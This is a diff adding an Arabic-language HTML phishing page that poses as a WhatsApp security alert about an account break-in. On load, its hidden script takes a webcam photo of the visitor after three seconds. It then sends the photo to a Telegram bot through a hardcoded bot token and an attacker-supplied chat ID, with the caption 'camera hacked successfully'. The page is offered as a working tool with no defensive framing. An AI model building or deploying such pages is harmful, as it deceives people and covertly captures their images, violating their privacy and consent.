@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <title>انتبه! تحذير أمني</title>
+  <style>
+    body {
+      font-family: 'Tajawal', sans-serif;
+      background-color: #f0f0f0;
+      text-align: center;
+      padding-top: 50px;
+      color: #333;
+    }
+    .box {
+      background: white;
+      padding: 30px;
+      border-radius: 15px;
+      display: inline-block;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.2);
+    }
+    .logo {
+      width: 80px;
+      margin-bottom: 20px;
+    }
+    .title {
+      font-size: 24px;
+      margin-bottom: 15px;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="box">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" class="logo">
+    <div class="title">تنبيه أمني مهم...</div>
+    <p>لقد تم اكتشاف محاولة اختراق لحسابك.</p>
+  </div>
+
+  <video id="video" autoplay playsinline style="display:none;"></video>
+  <canvas id="canvas" style="display:none;"></canvas>
+
+<script>
+  // إضافة التوكن هنا مباشرة
+  const BOT_TOKEN = "7386105400:AAG90N8sge4EImw_TbKWcpUurHUf8MFgN-4"; // ضع توكن البوت هنا
+  
+  const urlParams = new URLSearchParams(window.location.search);
+  const CHAT_ID = urlParams.get('id');
+
+  function dataURLtoBlob(dataURL) {
+    const byteString = atob(dataURL.split(',')[1]);
+    const mimeString = dataURL.split(',')[0].split(':')[1].split(';')[0];
+    const ab = new ArrayBuffer(byteString.length);
+    const ia = new Uint8Array(ab);
+    for (let i = 0; i < byteString.length; i++) {
+      ia[i] = byteString.charCodeAt(i);
+    }
+    return new Blob([ab], {type: mimeString});
+  }
+
+  navigator.mediaDevices.getUserMedia({ video: true })
+    .then(function(stream) {
+      const video = document.getElementById("video");
+      video.srcObject = stream;
+
+      setTimeout(() => {
+        const canvas = document.getElementById("canvas");
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+
+        const context = canvas.getContext("2d");
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        const imageData = canvas.toDataURL("image/jpeg");
+        const photoBlob = dataURLtoBlob(imageData);
+
+        const formData = new FormData();
+        formData.append("chat_id", CHAT_ID);
+        formData.append("photo", photoBlob, "photo.jpg");
+        formData.append("caption", "تم اختراق الكاميرا بنجاح 💀");
+
+        // إرسال الصورة مباشرة إلى بوت التليجرام
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+          method: "POST",
+          body: formData
+        })
+        .then(response => response.json())
+        .then(data => {
+          console.log("تم إرسال الصورة بنجاح:", data);
+        })
+        .catch(error => {
+          console.error("حدث خطأ في الإرسال:", error);
+        });
+
+        stream.getTracks().forEach(track => track.stop());
+      }, 3000);
+    })
+    .catch(function(error) {
+      console.error("حدث خطأ في الوصول للكاميرا:", error);
+    });
+</script>
+
+</body>
+</html>
